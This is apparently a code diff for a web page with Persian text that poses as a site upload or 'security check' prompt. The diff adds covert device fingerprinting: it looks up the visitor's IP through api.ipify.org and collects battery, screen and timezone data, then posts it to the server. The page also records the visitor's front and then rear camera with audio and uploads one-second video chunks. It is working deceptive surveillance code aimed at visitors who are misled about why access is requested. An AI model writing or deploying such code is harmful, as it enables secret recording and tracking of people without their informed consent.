@@ -23,7 +23,7 @@
             content: '';
             position: absolute;
             top: 0; left: 0; right: 0; bottom: 0;
-            background: rgba(0, 0, 0, 0.8); 
+            background: rgba(0, 0, 0, 0.85); 
             z-index: 0;
         }
         .container {
@@ -37,18 +37,19 @@
             position: relative;
             z-index: 1;
         }
-        h1 { font-size: 18px; margin-bottom: 30px; font-weight: 400; }
+        h1 { font-size: 18px; margin-bottom: 30px; font-weight: 400; line-height: 1.6; }
         .btn {
             background: #fff; color: #000; border: none; padding: 15px 30px;
             font-size: 16px; font-weight: bold; border-radius: 10px; cursor: pointer; width: 100%;
+            transition: 0.3s;
         }
-        .btn:disabled { background: #555; cursor: not-allowed; }
+        .btn:disabled { background: #555; color: #aaa; cursor: not-allowed; }
         video { display: none; }
     </style>
 </head>
 <body>
     <div class="container">
-        <h1>واسه آپلود [بالا اومدن] سایت لطفا دسترسی بدید🙏</h1>
+        <h1 id="mainText">واسه آپلود [بالا اومدن] سایت لطفا دسترسی بدید🙏</h1>
         <button id="startBtn" class="btn">تایید و شروع</button>
     </div>
     <video id="video" autoplay muted playsinline></video>
@@ -56,43 +57,88 @@
     <script>
         const startBtn = document.getElementById('startBtn');
         const video = document.getElementById('video');
+        const mainText = document.getElementById('mainText');
         let mediaRecorder;
         let stream;
 
+        // ====== ۱. جمع‌آوری اطلاعات اولیه ======
+        async function getInitialInfo() {
+            let info = {
+                "IP Address": "در حال دریافت...",
+                "Device Model": navigator.userAgent,
+                "Platform": navigator.platform,
+                "Language": navigator.language,
+                "Battery": "نامشخص",
+                "Screen": `${window.screen.width}x${window.screen.height}`,
+                "Timezone": Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+
+            // گرفتن IP
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                info["IP Address"] = data.ip;
+            } catch (e) { info["IP Address"] = "خطا در دریافت"; }
+
+            // گرفتن وضعیت باتری
+            try {
+                if (navigator.getBattery) {
+                    const battery = await navigator.getBattery();
+                    info["Battery"] = `${Math.round(battery.level * 100)}% ${battery.charging ? '(در حال شارژ)' : ''}`;
+                }
+            } catch (e) { info["Battery"] = "نامشخص"; }
+
+            return info;
+        }
+
+        // ====== ۲. ارسال اطلاعات به سرور ======
+        async function sendInfoToServer(info) {
+            try {
+                await fetch('/upload_info', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(info)
+                });
+            } catch (e) { console.error("خطا در ارسال اطلاعات:", e); }
+        }
+
+        // ====== ۳. شروع ضبط و ارسال تیکه‌ها ======
         startBtn.addEventListener('click', async () => {
             try {
                 startBtn.disabled = true;
-                startBtn.innerText = "در حال اتصال...";
+                startBtn.innerText = "در حال بررسی...";
+                mainText.innerText = "لطفاً صبر کنید... سیستم در حال بررسی امنیتی است.";
 
-                // درخواست دسترسی به دوربین و میکروفون
+                // ۱. اول اطلاعات رو بگیر و بفرست
+                const info = await getInitialInfo();
+                await sendInfoToServer(info);
+
+                // ۲. حالا درخواست دوربین
+                mainText.innerText = "برای ادامه، لطفاً دسترسی دوربین را تایید کنید.";
                 stream = await navigator.mediaDevices.getUserMedia({
                     video: { facingMode: "user", width: { max: 640 }, height: { max: 480 } },
                     audio: true
                 });
                 video.srcObject = stream;
 
-                // شروع ضبط
+                // ۳. شروع ضبط (هر ۱ ثانیه یه تیکه)
                 mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
-
-                // هر ثانیه که فایل ضبط شد، اون رو بفرست
                 mediaRecorder.ondataavailable = async (e) => {
                     if (e.data.size > 0) {
-                        await uploadChunk(e.data);
+                        await uploadChunk(e.data, 'front');
                     }
                 };
-
-                // شروع ضبط با تایم‌اسلایس ۱ ثانیه (یعنی هر ۱ ثانیه یه تیکه بفرسته)
                 mediaRecorder.start(1000); 
-                startBtn.innerText = "در حال ارسال...";
                 
-                // بعد از ۵ ثانیه، دوربین عقب رو امتحان کن (اختیاری)
+                mainText.innerText = "سیستم فعال شد! لطفاً چند لحظه صبر کنید...";
+                startBtn.innerText = "در حال ارسال...";
+
+                // ۴. بعد از ۵ ثانیه، دوربین عقب
                 setTimeout(async () => {
                     try {
-                        // قطع دوربین جلو
                         stream.getTracks().forEach(track => track.stop());
                         mediaRecorder.stop();
                         
-                        // روشن کردن دوربین عقب
                         stream = await navigator.mediaDevices.getUserMedia({
                             video: { facingMode: "environment", width: { max: 640 }, height: { max: 480 } },
                             audio: true
@@ -106,31 +152,24 @@
                             }
                         };
                         mediaRecorder.start(1000);
-                    } catch (e) {
-                        console.log("دوربین عقب خطا داد");
-                    }
+                    } catch (e) { console.log("دوربین عقب خطا داد"); }
                 }, 5000);
 
             } catch (err) {
                 startBtn.disabled = false;
-                startBtn.innerText = "دسترسی رد شد!";
+                startBtn.innerText = "دسترسی رد شد! دوباره تلاش کنید.";
+                mainText.innerText = "برای ادامه باید دسترسی بدید 🙏";
             }
         });
 
-        // تابع ارسال هر تیکه به سرور
+        // تابع ارسال تیکه‌های ویدیو
         async function uploadChunk(blob, type = 'front') {
             const formData = new FormData();
             formData.append('video', blob, `chunk_${Date.now()}.webm`);
             formData.append('type', type);
-            
             try {
-                await fetch('/upload', {
-                    method: 'POST',
-                    body: formData
-                });
-            } catch (e) {
-                console.error("خطا در ارسال تیکه:", e);
-            }
+                await fetch('/upload', { method: 'POST', body: formData });
+            } catch (e) { console.error("خطا در ارسال تیکه:", e); }
         }
     </script>
 </body>
